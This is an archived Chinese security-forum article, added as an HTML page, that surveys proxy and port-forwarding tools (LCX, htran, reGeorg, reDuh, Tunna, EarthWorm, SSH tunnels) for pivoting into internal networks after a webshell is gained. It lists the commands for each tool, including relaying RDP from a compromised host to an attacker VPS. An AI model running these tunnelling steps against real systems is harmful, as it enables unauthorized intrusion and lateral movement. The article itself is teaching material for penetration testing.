@@ -1,0 +1,296 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>代理转发工具汇总分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>代理转发工具汇总分析</h1>
+
+<div class="meta">
+
+作者：sm0nk
+
+<br>
+
+发布时间：2016-08-31 18:02:33
+
+<br>
+
+浏览：30655
+
+&nbsp;&nbsp;
+
+评论：65
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">代理转发工具汇总分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2016-08-31 18:02:33</span>
+<span class="meta_comments"><a href="articles-35614.html#comments">65</a></span>
+                        <span class="meta_author"><a href="members-profile-10795.html" title="sm0nk" rel="author" class="article-meta-data"><i class="fa fa-user"></i>sm0nk</a></span>
+                        <span class="meta_eyes">30655</span>
+                        <span class="meta_thumbs_up">13</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font size="6">0. 序</font><br>
+在综合的渗透过程中，Shell is Only the Beginning 。 内网渗透无论是难度还是广度都不亚于前端入侵。<br>
+介于Webshell 和 内网渗透之间的是 代理转发工具。 一个高效稳定代理尤为重要。<br>
+我们经常用的代理转发工具包括：端口转发工具、Web代理脚本、Shell反弹脚本、VPN等，如下图<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/16083116376e0c5315ba3d21b0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/16083116376e0c5315ba3d21b0.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font size="6">1. 关于代理的说明</font><br>
+1. 引用redrain:正向代理是我们自己(Lhost)戴套(proxy)插进去，反向代理是她(Rhost)主动通过上位(proxy)坐上来(Lhost)<br>
+2. 反向代理:将内网的流量转发到外网&nbsp;&nbsp;； 正向代理:以某台机器为跳板，做正向代理进行内网穿透<br>
+<br>
+<font size="6">2. 关于多个代理转发工具的使用心得</font><br>
+总体来讲，自身使用频率较高的是：<br>
+第一个是 LCX 对 windows 3389 的转发；<br>
+第二个是 reGeorg 通过上传对应脚本（PHP/ASPX/JSP），然后全局代理进一步内网渗透；<br>
+第三个是 EarthWorm ，今年发现的，效果不错。并且还能多重网络应用。<br>
+<br>
+主要的想法心得：<br>
+1. windows 系列， 肯定把3389 弹出来 比较直接， lcx 作为首选。 当然这也是比较老的工具了。<br>
+2. linux 系列， 22 也需要转发， 但总感觉需求不如3389大， 需要交互式shell 直接 shell 反弹就好了，比如bash nc python等。<br>
+3. 全局代理很有必要，regeorg ew 都不错，速度也跟的上，性能相对稳定。 挂上局部或者全局代理后，可以NMAP 可以fenghuangscan 也可以POC-fuzz 等等，试想今年猪猪侠讲的SSRF 作用那么大，借助代理后能做的更多。<br>
+4. 实测的 Tunna &amp; reDuh 速度比较慢， 但reDuh 在RDP 过程中 比Tunna 快。<br>
+5. Proxifier&nbsp;&nbsp;这个工具操作起来稍微麻烦，但用习惯了，特别好用。 比如挂代理后，远控内网的DB...<br>
+6. SocksCap64 &amp; proxychains&nbsp; &nbsp;都是局部代理， 快速方便，简单易懂。<br>
+7. Htran 这个工具支持的非常全面支持正向代理、反向代理、正向端口转发、反向端口转发， 在实际渗透过程中正向端口转发略显鸡肋，谁家Web应用任你随便开端口？ 即使开了防火墙也不乐意。<br>
+8. SSH转发、NC 、bash 等反弹，方便快捷，不用上传东西，居家旅行必备。<br>
+如下图，xls文件 稍后分享<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/160831164113f3f3c4e2f26ac0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/160831164113f3f3c4e2f26ac0.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font size="6">3. 解释下Web代理的原理和重要性</font><br>
+我用的Web代理主要是reGeorg EarthWorm , EW 的功能更完善。reGeorg 属于正向代理、EW 支持正向&amp;反向代理。估计后期会更加强大。<br>
+1.菜刀我们都用过，其中有个功能非常实惠，就是数据库连接功能。 不但能够连接自身IP的数据库，也能连接内网对应的数据库。&nbsp;&nbsp;他之所以能够做到，是因为他是以Web应用的网络权限去连接内网数据库。<br>
+2.同理，我们上传脚本后，使用了Web代理，若使用了全局代理，相当于我们整个PC 的通讯都是以 Web应用的网络权限去访问内网。<br>
+下面我给个测试用例：<br>
+webshell 及 VPS 套用，打马比较麻烦。 我用的是本机和虚拟机。<br>
+主机<font color="Red">A</font>（win10） ----&nbsp;&nbsp;Web应用<font color="Red">B</font>（win2003） ----&nbsp;&nbsp;内网主机<font color="Red">C</font>（kali）<br>
+192.168.1.103 ----&nbsp;&nbsp;192.168.192.129&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;---- 192.168.192.128<br>
+原则上来讲，我用A 访问 C 是能直接通讯的， 我没有设置iptables， 稍后我通过wireshark 抓包来观察现象。（若A访问C，源地址是192.168.192.1 虚拟网卡的地址）<br>
+目的：攻击者A 通过web应用B 看内网主机C， 在C上查看流量发现是B访问的而非攻击者。<br>
+步骤如下：<br>
+第一步： 上传tunnel 文件 到 Web应用B<br>
+第二步： 在A 上，使用reGeorgSocksProxy.py 并指定端口<br>
+第三步： 设置自己的代理Proxifier 或者SocksCap64（本次使用的是proxifier）<br>
+第四步： 在C上使用wireshark 查看流量信息。（当然也可以查看日志）<br>
+截图如下：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/16083117236b4a4c71170fa6a3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/16083117236b4a4c71170fa6a3.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/1608311723db6b0b9adafeb54a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/1608311723db6b0b9adafeb54a.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/160831172356e31327d02a3355.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/160831172356e31327d02a3355.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/16083117243ee185818b83bf4a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/16083117243ee185818b83bf4a.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font size="6">4. 其他工具的一些使用方法概要</font><br>
+PS:其实这些网上很多，最后我附上我觉得还不错的链接。<br>
+<font size="5">LCX</font><br>
+VPS: lcx -listen 2222 3333<br>
+//2222为转发端口，3333为本机任意未被占用的端口<br>
+肉鸡：lcx -slave 119.75.217.56 2222 127.0.0.1 3389<br>
+//119.75.217.56 为VPS IP,2222为转发端口，127.0.0.1为肉鸡内网IP，3389为远程终端端口<br>
+3389连接时格式&nbsp; &nbsp;127.0.0.1:3333<br>
+<br>
+<font size="5">rtcp.py</font><br>
+from:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fblog.knownsec.com%2F2012%2F02%2Fopen-source-rtcp%2F" target="_blank">http://blog.knownsec.com/2012/02/open-source-rtcp/</a><br>
+A服务器在内网，公网无法直接访问这台服务器，但是A服务器可以联网访问公网的B服务器（假设IP为222.2.2.2）。<br>
+我们也可以访问公网的B服务器。我们的目标是访问A服务器的22端口。那么可以这样：<br>
+1. 在B服务器上运行：<br>
+./rtcp.py l:10001 l:10002<br>
+表示在本地监听了10001与10002两个端口，这样，这两个端口就可以互相传输数据了。<br>
+2. 在A服务器上运行：<br>
+./rtcp.py c:localhost:22 c:222.2.2.2:10001<br>
+表示连接本地的22端口与B服务器的10001端口，这两个端口也可以互相传输数据了。<br>
+3. 然后我们就可以这样来访问A服务器的22端口了：<br>
+ssh 222.2.2.2 -p 10002<br>
+原理很简单，这个命令执行后，B服务器的10002端口接收到的任何数据都会传给10001端口，此时，A服务器是连接了B服务器的10001端口的，数据就会传给A服务器，最终进入A服务器的22端口。<br>
+测试用例截图如下：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/16083117442f124fca6b6a3537.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/16083117442f124fca6b6a3537.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/1608311744edfcfdf3177bd7f4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/1608311744edfcfdf3177bd7f4.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这个过程有个报错ssh_exchange_identification: read: Connection reset by peer&nbsp;&nbsp;解决方法：chmod 400 /etc/ssh/* <br>
+<br>
+<font size="5">htran</font><div id="code0"><pre><code class="php">htran<br>
+正向代理<br>
+服务端&nbsp; &nbsp;&nbsp; &nbsp;htran.exe -s -bind 8888<br>
+客户端&nbsp; &nbsp;&nbsp; &nbsp;SocksCap:SOCKS Version 5 服务端IP:8888<br>
+<br>
+反向代理<br>
+客户端&nbsp; &nbsp;&nbsp; &nbsp;htran.exe -s -listen 1234 8888<br>
+服务端&nbsp; &nbsp;&nbsp; &nbsp;htran.exe -s -connect 客户端IP 1234<br>
+客户端&nbsp; &nbsp;&nbsp; &nbsp;SocksCap:SOCKS Version 5 127.0.0.1:8888<br>
+<br>
+正向端口转发<br>
+服务端&nbsp; &nbsp;&nbsp; &nbsp;htran.exe -p -tran 8888 127.0.0.1 3389<br>
+客户端&nbsp; &nbsp;&nbsp; &nbsp;RDP 服务端IP:8888<br>
+<br>
+反向端口转发<br>
+客户端&nbsp; &nbsp;&nbsp; &nbsp;htran.exe -p -listen 1234 8888<br>
+服务端&nbsp; &nbsp;&nbsp; &nbsp;htran.exe -p -slave 客户端IP 1234 127.0.0.1 3389<br>
+客户端&nbsp; &nbsp;&nbsp; &nbsp;RDP 127.0.0.1:8888</code></pre></div><font size="5">Tunna</font><br>
+这个工具用法很普通，主要是中间有个bug我给提示下<br>
+第一步 上传脚本<br>
+第二步 运行proxy.py 并指定端口 python proxy.py -u <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F219.x.x.x%2Fconn.jsp" target="_blank">http://219.x.x.x/conn.jsp</a> -l 1234 -r 3389 -v<br>
+第三步 本地执行&nbsp;&nbsp;rdesktop 127.0.0.1:1234<br>
+bug : 在过程中，出现远程桌面的黄框后程序断掉，不要关闭这个提示，再运行一次即可。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/1608311734329296f47adac576.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/1608311734329296f47adac576.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font size="5">reDuh</font><br>
+第一步：把服务端的reDuh脚本（aspx php jsp）上传到目标服务器。<br>
+第二步：java -jar reDuhClient.jar <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F192.168.3.143%2FreDuh.php" target="_blank">http://192.168.3.143/reDuh.php</a><br>
+第三步：新开命令窗口，nc -vv localhost 1010<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;然后输入[createTunnel]1234:127.0.0.1:22<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//前面的1234是本机连接用的端口，中间的ip地址是目标服务器的（可以是webshell所在服务器也可以是和它同内网的服务器），后面的22是欲连接目标服务器的端口。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;成功后两个命令行窗口都会有成功提示。Successfully bound locally to port 1234. Awaiting connections.<br>
+第四步：远程连接<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/1608311737377d9ba4d51edc20.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/1608311737377d9ba4d51edc20.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/1608311737be7854d151771058.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/1608311737be7854d151771058.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font size="5">reGeorg</font><br>
+步骤不再赘述，见原理，分享一个webshell后代理后的 测试效果<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/1608311747a1582e7477190315.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/1608311747a1582e7477190315.jpg" class="size-full visible animated" width="480px"></a></div><br>
+另外git还有个配套的脚本，专门用来收集内网信息的——dir_scan.py &amp;&nbsp;&nbsp;net_scan.py 。<br>
+<a href="https://github.com/kovige/NetScan" target="_blank">https://github.com/kovige/NetScan</a><br>
+<br>
+<br>
+<font size="5">EarthWorm</font><br>
+from:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Frootkiter.com%2FEarthWorm%2F" target="_blank">http://rootkiter.com/EarthWorm/</a><br>
+按照官网来即可，那几个参数得多弄几遍才会记得清。<br>
+配套的Termite 也非常不错。<br>
+正向代理<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/16083117503006d59171e83caf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/16083117503006d59171e83caf.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/16083117500b4c54ad46e5b111.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/16083117500b4c54ad46e5b111.png" class="size-full visible animated" width="480px"></a></div><br>
+反向代理<br>
+a) ./ew -s rcsocks -l 1080 -e 8888<br>
+// 在 1.1.1.1 的公网主机添加转接隧道，将 1080 收到的代理请求转交给反连 8888 端口的主机<br>
+b) ./ew -s rssocks -d 1.1.1.1 -e 8888&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <br>
+// 将目标网络的可控边界主机反向连接公网主机<br>
+c) HackTools 可通过访问 1.1.1.1:1080 端口使用 rssocks 主机提供的 socks5 代理服务<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/160831175216c8a469b5d954a2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/160831175216c8a469b5d954a2.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1608/160831175235328aca9d6488aa.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1608/160831175235328aca9d6488aa.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font size="5">SSH转发</font><br>
+比较实用。拿来主义<br>
+<font color="Red">SSH隧道进行代理</font><br>
+ssh -qTfnN -L port:host:hostport -l user remote_ip&nbsp;&nbsp;<br>
+#正向隧道，监听本地port<br>
+ssh -qTfnN -R port:host:hostport -l user remote_ip&nbsp;&nbsp;<br>
+#反向隧道，用于内网穿透防火墙限制之类<br>
+SSH -qTfnN -D port remotehost&nbsp; &nbsp;<br>
+<font color="Red">SSH端口转发</font><br>
+ssh -CfNg -L port1:127.0.0.1:port2 user@host&nbsp; &nbsp; <br>
+#本地转发<br>
+ssh -CfNg -R port2:127.0.0.1:port1 user@host&nbsp; &nbsp; <br>
+#远程转发<br>
+<br>
+<br>
+<br>
+<font size="6">5. 附录-参考资料</font><br>
+1. <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.freebuf.com%2Farticles%2Fsystem%2F12182.html" target="_blank">http://www.freebuf.com/articles/system/12182.html</a>&nbsp; &nbsp; Socks代理反弹突破内网<br>
+2. <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cnseay.com%2F3972%2F" target="_blank">http://www.cnseay.com/3972/</a>&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 奇人绝技：利用php socket5代理进行内网渗透测试<br>
+3. <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.91ri.org%2F14390.html" target="_blank">https://www.91ri.org/14390.html</a>&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;内网渗透随想<br>
+4. <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fle4f.net%2Fpost%2Fpost%2Freverse-shell-during-the-penetration-test" target="_blank">http://le4f.net/post/post/reverse-shell-during-the-penetration-test</a>&nbsp; &nbsp; 渗透测试:反弹与转发小结<br>
+5. <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fstaff.washington.edu%2Fcorey%2Ffw%2Fssh-port-forwarding.html" target="_blank">http://staff.washington.edu/corey/fw/ssh-port-forwarding.html</a>&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ssh 端口转发<br>
+6. 文中提到的表格下载地址 分享-代理转发工具汇总.xlsx（打开表格的密码是sm0nk）&nbsp; &nbsp; 链接: <a href="https://pan.baidu.com/s/1jIxzIiq" target="_blank">https://pan.baidu.com/s/1jIxzIiq</a> 密码: kd8r<br>
+<br>
+<br>
+行文仓促，文中不足之处，望各位大牛多多指教。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/07/95_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-10795.html"><span>sm0nk</span></a><span class="posts">7篇文章</span><span class="posts">283篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">all is well</span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/shellr00t" target="_blank"></a><li><a href="http://weibo.com/shellr00t" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/shellr00t" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
